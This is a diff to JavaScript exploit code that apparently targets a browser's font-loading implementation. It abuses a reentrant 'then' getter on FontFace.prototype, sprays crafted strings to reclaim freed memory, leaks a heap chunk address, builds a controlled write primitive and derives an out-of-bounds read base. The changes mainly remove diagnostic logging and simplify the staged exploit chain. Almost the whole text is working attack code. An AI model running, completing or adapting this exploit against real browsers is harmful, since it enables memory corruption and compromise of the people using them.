@@ -2,7 +2,6 @@
 const state = { leak: null, oob: null };
 
 let savedThenDescriptor = null;
-let thenGetterCount = 0;
 let writeFamilyCounter = 0;
 //#endregion
 //#region State
@@ -12,24 +11,18 @@ function dropStringRefs() {
 }
 //#endregion
 //#region Trigger
-function thenGetterCalls() {
-  return thenGetterCount;
-}
-
 function installThenGetter(handler) {
-  savedThenDescriptor = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then') || null;
+  savedThenDescriptor = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
   let depth = 0;
   Object.defineProperty(FontFace.prototype, 'then', {
     configurable: true,
     get() {
-      if (depth === 0) {
-        depth = 1;
-        thenGetterCount += 1;
-        try {
-          handler();
-        } finally {
-          depth = 0;
-        }
+      if (depth) return undefined;
+      depth = 1;
+      try {
+        handler();
+      } finally {
+        depth = 0;
       }
       return undefined;
     },
@@ -37,8 +30,7 @@ function installThenGetter(handler) {
 }
 
 function restoreThenGetter() {
-  if (savedThenDescriptor) Object.defineProperty(FontFace.prototype, 'then', savedThenDescriptor);
-  else delete FontFace.prototype.then;
+  Object.defineProperty(FontFace.prototype, 'then', savedThenDescriptor);
   savedThenDescriptor = null;
 }
 
@@ -50,15 +42,8 @@ function addFamily(family, unicodeRange) {
   document.fonts.add(face);
 }
 
-function canvasContext() {
-  const canvas = typeof OffscreenCanvas !== 'undefined'
-    ? new OffscreenCanvas(10, 10)
-    : Object.assign(document.createElement('canvas'), { width: 10, height: 10 });
-  return canvas.getContext('2d');
-}
-
 function measure(family, sizePx, text = 'a') {
-  const ctx = canvasContext();
+  const ctx = new OffscreenCanvas(10, 10).getContext('2d');
   ctx.font = `${sizePx}px ${family}`;
   ctx.measureText(text);
 }
@@ -76,9 +61,9 @@ function buildTableBytes(spec) {
   const a = new Uint8Array(LAYOUT.stringLen);
   for (let i = 0; i < LAYOUT.bucketCount; i += 1) {
     const o = LAYOUT.valueCharOffset + LAYOUT.bucketStride * i;
-    writeU64(a, o, spec.buffer || 0n);
-    writeU32(a, o + 8, spec.cap || 0);
-    writeU32(a, o + 12, spec.size || 0);
+    writeU64(a, o, spec.buffer);
+    writeU32(a, o + 8, spec.cap);
+    writeU32(a, o + 12, spec.size);
   }
   return a;
 }
@@ -118,11 +103,10 @@ function detectLeak(str) {
 //#endregion
 //#region Leak
 function runLeakRound(config) {
-  const LAYOUT = activeLayout();
   const nKeys = config.keysInGetter;
   const sprayN = config.spray;
   const family = 'galberik_2_0_fake_font_leak';
-  const bytes = buildTableBytes({ buffer: 0, cap: 0, size: 0 });
+  const bytes = buildTableBytes({ buffer: 0n, cap: 0, size: 0 });
   const spray = [];
   addFamily(family, null);
   let triggered = false;
@@ -148,55 +132,17 @@ function runLeakRound(config) {
     restoreThenGetter();
   }
 
-  let hit = null;
-  let hitIndex = -1;
   for (let i = 0; i < spray.length; i += 1) {
-    const d = detectLeak(spray[i]);
-    if (d) {
-      hit = d;
-      hitIndex = i;
-      break;
-    }
+    const hit = detectLeak(spray[i]);
+    if (hit) return { chunk: hit.chunk, str: spray[i] };
   }
-  let diag = null;
-  if (!hit) {
-    const samples = [];
-    let changed = 0;
-    for (let i = 0; i < spray.length; i += 1) {
-      const s = spray[i];
-      let diffs = [];
-      for (let j = 0; j < LAYOUT.stringLen; j += 1) {
-        const c = s.charCodeAt(j) & 0xff;
-        if (c !== bytes[j]) {
-          if (diffs.length < 12) diffs.push([j, c, bytes[j]]);
-          else diffs.push([j]);
-        }
-      }
-      if (diffs.length) {
-        changed += 1;
-        if (samples.length < 3) {
-          const states = [];
-          for (let b = 0; b < LAYOUT.bucketCount; b += 1) {
-            const st = bucketState(s, b);
-            states.push([st.size, st.cap, toHex(st.buffer), st.inlineFrom, st.inlineTo, toHex(st.inlinePtr)]);
-          }
-          samples.push({ i, len: s.length, diffs: diffs.slice(0, 12), diffCount: diffs.length, states });
-        }
-      }
-    }
-    diag = { getterCalls: thenGetterCalls(), nKeys, sprayLen: spray.length, changed, samples };
-  }
-  return { ok: !!hit, spray, hit, hitIndex, diag };
+  fail('Unable to reclaim leak chunk');
 }
 
 function runStageLeak(config) {
   const r = runLeakRound(config);
-  if (!r.ok) fail('Unable to reclaim leak chunk', r.diag);
-  config.chunk = r.hit.chunk;
-  state.leak = {
-    chunk: r.hit.chunk,
-    str: r.spray[r.hitIndex],
-  };
+  config.chunk = r.chunk;
+  state.leak = { chunk: r.chunk, str: r.str };
 }
 //#endregion
 //#region Write
@@ -234,53 +180,27 @@ function runWriteRound(target, from, to, config) {
   }
 
   const targetBig = BigInt(target);
-  let reclaimed = false;
-  const diagChanged = [];
   for (let i = 0; i < spray.length; i += 1) {
     for (let b = 0; b < LAYOUT.bucketCount; b += 1) {
       const st = bucketState(spray[i], b);
-      if (st.size === 1 && st.cap === 1 && st.buffer === targetBig) {
-        reclaimed = true;
-        break;
-      }
-      if (st.size !== 0 || st.cap !== 1 || st.buffer !== targetBig) {
-        diagChanged.push([i, b, st.size, st.cap, toHex(st.buffer)]);
-      }
+      if (st.size === 1 && st.cap === 1 && st.buffer === targetBig) return;
     }
-    if (reclaimed) break;
   }
-  let diag = null;
-  if (!reclaimed) {
-    diag = {
-      getterCalls: thenGetterCalls(),
-      nKeys,
-      sprayLen: spray.length,
-      changed: diagChanged.length,
-      samples: diagChanged.slice(0, 12),
-    };
-  }
-  return { ok: reclaimed, diag };
-}
-
-function stageWrite16(target, from, to, config) {
-  const r = runWriteRound(target, from, to, config);
-  if (!r.ok) fail('Unable to reclaim write target', r.diag);
+  fail('Unable to reclaim write target');
 }
 //#endregion
 //#region OOB
 function stageOob(config) {
   const LAYOUT = activeLayout();
   if (!state.leak) fail('Leak chunk is not available');
-  const chars = state.leak.chunk + BigInt(LAYOUT.dataDelta);
-  stageWrite16(chars, 2, LAYOUT.unicodeRangeMax, config);
   const str = state.leak.str;
+  const chars = state.leak.chunk + BigInt(LAYOUT.dataDelta);
+  runWriteRound(chars, 2, LAYOUT.unicodeRangeMax, config);
   let ptr = 0n;
   for (let i = 7; i >= 0; i -= 1) ptr = (ptr << 8n) | BigInt(str.charCodeAt(8 + i) & 0xff);
-  if (ptr === 0n && str.length >= 16) fail('Unable to derive OOB base');
-  stageWrite16(state.leak.chunk, 2, LAYOUT.unicodeRangeMax, config);
-  const base = ptr === 0n ? null : ptr;
-  state.oob = { str: state.leak.str, base };
-  config.oobBase = base;
+  if (ptr === 0n) fail('Unable to derive OOB base');
+  runWriteRound(state.leak.chunk, 2, LAYOUT.unicodeRangeMax, config);
+  state.oob = { str };
 }
 
 function oobByte(off) {
